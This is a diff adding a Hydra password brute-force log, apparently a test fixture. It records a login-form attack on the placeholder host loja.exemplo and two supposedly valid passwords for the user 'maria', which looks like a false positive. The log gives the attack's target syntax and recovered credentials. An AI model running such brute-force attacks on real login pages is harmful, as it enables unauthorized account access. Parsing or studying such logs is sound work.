@@ -1,0 +1,9 @@
+Hydra v9.6 (c) 2023 by van Hauser/THC & David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-30 14:18:31
+[DATA] max 9 tasks per 1 server, overall 9 tasks, 9 login tries (l:3/p:3), ~1 try per task
+[DATA] attacking http-post-form://loja.exemplo:80/conta/entrar:usuario=^USER^&senha=^PASS^:F=inválidos
+[80][http-post-form] host: loja.exemplo   misc: /conta/entrar:usuario=^USER^&senha=^PASS^:F=inválidos   login: maria   password: Abc1/xyz
+[80][http-post-form] host: loja.exemplo   misc: /conta/entrar:usuario=^USER^&senha=^PASS^:F=inválidos   login: maria   password: Abc123
+1 of 1 target successfully completed, 2 valid passwords found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-30 14:18:32
